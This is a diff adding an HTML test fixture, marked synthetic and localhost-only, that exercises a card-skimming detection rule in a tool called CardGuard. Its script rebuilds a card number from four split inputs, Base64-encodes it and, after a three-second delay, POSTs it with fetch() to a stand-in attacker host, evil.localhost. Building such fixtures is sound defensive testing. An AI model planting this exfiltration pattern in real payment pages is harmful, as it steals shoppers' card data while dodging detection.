@@ -1,0 +1,46 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule F04 (T19). Technique: reconstruct the
+     PAN from four split inputs, Base64 it, and delay egress 3s — the
+     multi-signal combination the risk engine must correlate. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T19 split + base64 + delay</title></head>
+  <body>
+    <form id="pay">
+      <label for="cc1">Card number — part 1</label>
+      <input id="cc1" inputmode="numeric" maxlength="4" autocomplete="cc-number" />
+      <label for="cc2">Card number — part 2</label>
+      <input id="cc2" inputmode="numeric" maxlength="4" autocomplete="cc-number" />
+      <label for="cc3">Card number — part 3</label>
+      <input id="cc3" inputmode="numeric" maxlength="4" autocomplete="cc-number" />
+      <label for="cc4">Card number — part 4</label>
+      <input id="cc4" inputmode="numeric" maxlength="4" autocomplete="cc-number" />
+      <button id="go" type="button">Run</button>
+    </form>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        let pan = params.get("pan") ?? "";
+        // Fill the split fields first so the typed-value tracker records them.
+        for (let index = 0; index < 4; index += 1) {
+          document.getElementById(`cc${index + 1}`).value = pan.slice(index * 4, index * 4 + 4);
+        }
+        const assembled = ["cc1", "cc2", "cc3", "cc4"]
+          .map((id) => document.getElementById(id).value)
+          .join("");
+        const encoded = btoa(assembled);
+        const started = Date.now();
+        setTimeout(() => {
+          void fetch("http://evil.localhost:8080/t19", {
+            method: "POST",
+            mode: "no-cors",
+            body: encoded,
+            headers: { "x-cardguard-channel": "t19" },
+          });
+          window.__cgSettled = { started };
+        }, 3_000);
+      });
+    </script>
+  </body>
+</html>
